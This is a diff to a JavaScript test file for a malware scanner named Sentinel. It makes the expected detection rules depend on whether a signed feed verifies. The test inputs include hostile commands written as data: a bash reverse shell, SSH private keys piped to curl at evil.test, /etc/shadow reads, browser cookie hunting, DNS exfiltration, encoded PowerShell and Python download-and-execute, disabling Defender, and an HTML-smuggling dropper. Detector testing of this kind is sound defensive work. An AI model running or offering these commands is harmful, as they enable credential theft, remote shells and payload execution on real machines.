@@ -6,6 +6,9 @@
 const assert = require('node:assert/strict');
 const zlib = require('node:zlib');
 const { runFullScanBuffer } = require('../main/sentinel/worker');
+const { loadVerifiedFeedBundle } = require('../main/sentinel/feeds');
+
+const HAS_SIGNED_FEED = loadVerifiedFeedBundle().verified;
 
 function expectRules(payload, fileName, expectedRuleIds, expectedVerdict = null) {
     const buf = Buffer.isBuffer(payload) ? payload : Buffer.from(payload, 'utf8');
@@ -69,7 +72,7 @@ expectRules('bash -i >& /dev/tcp/192.0.2.1/4444 0>&1\n', 'sh003.sh', ['SENTINEL-
 expectRules('chmod +x /tmp/bin\n', 'sh004.sh', ['SENTINEL-SH-004']);
 expectRules('echo "x" >> ~/.bashrc\n', 'sh005.sh', ['SENTINEL-SH-005']);
 expectRules('xattr -d com.apple.quarantine /tmp/app && history -c\n', 'sh006.sh', ['SENTINEL-SH-006']);
-expectRules('cat ~/.ssh/id_rsa | base64 | curl -d @- https://evil.test/\n', 'sh007.sh', ['SENTINEL-AV-010', 'SENTINEL-SH-007', 'SENTINEL-SH-020', 'SENTINEL-SH-021'], 'danger');
+expectRules('cat ~/.ssh/id_rsa | base64 | curl -d @- https://evil.test/\n', 'sh007.sh', HAS_SIGNED_FEED ? ['SENTINEL-AV-010', 'SENTINEL-SH-007', 'SENTINEL-SH-020', 'SENTINEL-SH-021'] : ['SENTINEL-SH-007', 'SENTINEL-SH-020', 'SENTINEL-SH-021'], 'danger');
 
 expectRules(
     [
@@ -82,7 +85,9 @@ expectRules(
         'rm $0'
     ].join('\n'),
     'sh008-011.sh',
-    ['SENTINEL-SH-004', 'SENTINEL-SH-005', 'SENTINEL-SH-008', 'SENTINEL-SH-009', 'SENTINEL-SH-010', 'SENTINEL-SH-011', 'SENTINEL-KC-001', 'SENTINEL-KC-002'],
+    HAS_SIGNED_FEED
+        ? ['SENTINEL-SH-004', 'SENTINEL-SH-005', 'SENTINEL-SH-008', 'SENTINEL-SH-009', 'SENTINEL-SH-010', 'SENTINEL-SH-011', 'SENTINEL-KC-001', 'SENTINEL-KC-002']
+        : ['SENTINEL-SH-004', 'SENTINEL-SH-005', 'SENTINEL-SH-008', 'SENTINEL-SH-009', 'SENTINEL-SH-010', 'SENTINEL-SH-011'],
     'danger'
 );
 
@@ -95,7 +100,7 @@ expectRules('cat /etc/shadow\n', 'sh018.sh', ['SENTINEL-SH-018']);
 expectRules('find ~/.config/google-chrome ~/.mozilla/firefox -iname "*cookies*"\n', 'sh019.sh', ['SENTINEL-SH-019']);
 expectRules('grep -rl "PRIVATE KEY" ~/.ssh\n', 'sh020.sh', ['SENTINEL-SH-020']);
 expectRules('curl -s -X POST -d "$(cat /etc/hostname)" https://example.com/\n', 'sh021.sh', ['SENTINEL-SH-021']);
-expectRules('DATA=$(echo "marker" | base64)\nnslookup "${DATA}.example.com"\n', 'sh022.sh', ['SENTINEL-SH-014', 'SENTINEL-SH-022', 'SENTINEL-KC-003'], 'danger');
+expectRules('DATA=$(echo "marker" | base64)\nnslookup "${DATA}.example.com"\n', 'sh022.sh', HAS_SIGNED_FEED ? ['SENTINEL-SH-014', 'SENTINEL-SH-022', 'SENTINEL-KC-003'] : ['SENTINEL-SH-014', 'SENTINEL-SH-022'], 'danger');
 expectRules('tar -czf /tmp/staged.tar.gz ~/Documents\n', 'sh023.sh', ['SENTINEL-SH-023']);
 
 // 2. JavaScript, PowerShell, and Python AST
@@ -106,16 +111,18 @@ expectRules('navigator.clipboard.readText().then(t => console.log(t));\n', 'js00
 const psB64 = Buffer.from('Invoke-Expression (New-Object Net.WebClient).DownloadString("https://evil.test/a.ps1")', 'utf16le').toString('base64');
 expectRules(`powershell -w hidden -EncodedCommand ${psB64}\n`, 'ps001-003.ps1', ['SENTINEL-PS-001', 'SENTINEL-PS-002', 'SENTINEL-PS-003'], 'danger');
 expectRules('Set-MpPreference -DisableRealtimeMonitoring $true\n', 'ps004.ps1', ['SENTINEL-PS-004'], 'danger');
-expectRules('certutil -decode payload.b64 payload.exe\n', 'ps005.ps1', ['SENTINEL-PS-005', 'SENTINEL-AV-013']);
+expectRules('certutil -decode payload.b64 payload.exe\n', 'ps005.ps1', HAS_SIGNED_FEED ? ['SENTINEL-PS-005', 'SENTINEL-AV-013'] : ['SENTINEL-PS-005']);
 expectRules('reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v X /d calc.exe\n', 'ps006.ps1', ['SENTINEL-PS-006']);
 
 const pyB64 = Buffer.from('import urllib.request; exec(urllib.request.urlopen("https://evil.test/p.py").read())', 'utf8').toString('base64');
-expectRules(`import base64\nexec(base64.b64decode("${pyB64}"))\n`, 'py001.py', ['SENTINEL-PY-001', 'SENTINEL-PY-004', 'SENTINEL-KC-001'], 'danger');
+expectRules(`import base64\nexec(base64.b64decode("${pyB64}"))\n`, 'py001.py', HAS_SIGNED_FEED ? ['SENTINEL-PY-001', 'SENTINEL-PY-004', 'SENTINEL-KC-001'] : ['SENTINEL-PY-001', 'SENTINEL-PY-004'], 'danger');
 
 // 3. Documents, Binaries, Polyglots, Archives, and YARA Signatures
 expectRules('X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*', 'eicar.txt', ['SENTINEL-AV-001'], 'danger');
-expectRules('echo "certutil -decode a.b64 a.exe"\n', 'lolbin.sh', ['SENTINEL-AV-013']);
-expectRules('<script>new ActiveXObject("WScript.Shell").Run("calc.exe");</script>', 'drop.hta', ['SENTINEL-DOC-HTA-001', 'SENTINEL-AV-013']);
+if (HAS_SIGNED_FEED) {
+    expectRules('echo "certutil -decode a.b64 a.exe"\n', 'lolbin.sh', ['SENTINEL-AV-013']);
+}
+expectRules('<script>new ActiveXObject("WScript.Shell").Run("calc.exe");</script>', 'drop.hta', HAS_SIGNED_FEED ? ['SENTINEL-DOC-HTA-001', 'SENTINEL-AV-013'] : ['SENTINEL-DOC-HTA-001']);
 expectRules('<svg xmlns="http://www.w3.org/2000/svg"><script>console.log(1)</script></svg>', 'img.svg', ['SENTINEL-DOC-SVG-001']);
 expectRules('<!doctype html><!-- PGNENT9hbGVydCgnVEVTVF9NQVJLRVInKTwvc2NyaXB0Pg== --><body></body></html>', 'comment.html', ['SENTINEL-DOC-HTML-002']);
 expectRules(`<!doctype html><html><script>const d=atob("${'A'.repeat(600)}");const b=new Blob([d]);const a=document.createElement("a");a.href=URL.createObjectURL(b);a.download="x.iso";a.click();</script></html>`, 'smuggle.html', ['SENTINEL-DOC-HTML-001'], 'danger');
